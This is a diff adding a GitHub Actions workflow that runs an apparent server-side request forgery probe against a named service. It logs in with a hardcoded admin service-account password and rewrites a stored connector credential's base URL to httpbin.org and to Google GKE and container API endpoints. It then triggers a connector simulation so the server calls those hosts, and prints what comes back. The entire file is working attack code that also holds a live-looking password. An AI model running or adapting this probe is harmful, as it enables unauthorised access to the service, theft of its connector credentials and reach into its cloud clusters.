@@ -1,0 +1,37 @@
+name: artx-47166-probe4
+on:
+  workflow_dispatch: {}
+permissions: {contents: read}
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: egress-ip-and-access-token-variants
+        shell: bash
+        run: |
+          set +e
+          B="https://enable-ops-main01.enable-technologies.app"
+          mkdir -p w
+          for i in 1 2 3 4 5; do
+            curl -s -m 30 -D w/sh -c w/cj -o w/sb -X POST -H 'Content-Type: application/json' -d '{"email":"admin.serviceaccount@enable-ops-main01.enable-technologies.app","password":"Enable01!","identity_provider_id":"4a6655fc-95ba-44de-bc14-7762e93b7e44"}' "$B/api/security/session" -w "SESSION $i %{http_code}\n"
+            grep -qi '^authorization:' w/sh && break
+            sleep 15
+          done
+          TOK=$(grep -i '^authorization:' w/sh | tr -d '\r' | sed 's/^[Aa]uthorization: //')
+          NON=$(grep -i '^x-nonce:' w/sh | tr -d '\r' | sed 's/^[Xx]-[Nn]once: //' | cut -d, -f1)
+          CID="4c39ccbf-33a6-4490-9c67-0a92e4caba45"
+          RID="bec8b8b6-1a5a-4430-b61f-e473016b0554"
+          for URL in "https://httpbin.org/post" "https://connectgateway.googleapis.com/v1/projects/91452624756/locations/us-east1/memberships/enable-customer-01-dev-cluster/k8s/api/v1/namespaces?access_token=ya29.invalid" "https://container.googleapis.com/v1/projects/91452624756/locations/us-east1/clusters/enable-customer-01-dev-cluster?access_token=ya29.invalid"; do
+            echo "=== ORACLE $URL"
+            curl -s -m 60 -b w/cj -H "Authorization: $TOK" -H "X-Nonce: $NON" -o w/c2.json "$B/api/connector/credentials/$CID" -w "GETC2 %{http_code}\n"
+            python3 -c "import json,sys;c=json.load(open('w/c2.json'));c['base_resource_url']=sys.argv[1];json.dump(c,open('w/c2p.json','w'));open('w/c2v','w').write(str(c.get('version')))" "$URL"
+            curl -s -m 60 -b w/cj -X PUT -H "Authorization: $TOK" -H "X-Nonce: $NON" -H "Content-Type: application/json" -H "X-Etag: $(cat w/c2v)" --data-binary @w/c2p.json "$B/api/connector/credentials/$CID" -o /dev/null -w "PUTCRED %{http_code}\n"
+            curl -s -m 120 -b w/cj -X POST -H "Authorization: $TOK" -H "X-Nonce: $NON" -H "Content-Type: application/json" -d '{"data":{},"connector_version_code":"DELUXE_MERCHANT_SERVICES_1.0.0","connector_code":"DELUXE_MERCHANT_SERVICES"}' "$B/api/connector/recipes/$RID/simulate" -o w/sim.out -w "SIM %{http_code} %{size_download}\n"
+            python3 -c "import json;d=json.load(open('w/sim.out'));print('DATA',json.dumps(d.get('data'))[:1200]);[print('STEP',json.dumps({k:x.get(k) for k in ('endpoint_response','error_message','status_code')})[:1200]) for x in ((d.get('execution_log') or {}).get('step_execution_logs') or [])]"
+          done
+          echo "=== runner direct: jwks numeric URL baseline"
+          curl -s -m 20 -o /tmp/jw -w "JWKS %{http_code} %{size_download}\n" "https://container.googleapis.com/v1/projects/91452624756/locations/us-east1/clusters/enable-customer-01-dev-cluster/jwks"; head -c 200 /tmp/jw; echo
+          echo "=== runner direct: container API cluster get numeric"
+          curl -s -m 20 -o /tmp/cg -w "CLGET %{http_code} %{size_download}\n" "https://container.googleapis.com/v1/projects/91452624756/locations/us-east1/clusters/enable-customer-01-dev-cluster"; head -c 200 /tmp/cg; echo
+          echo ARTX_END
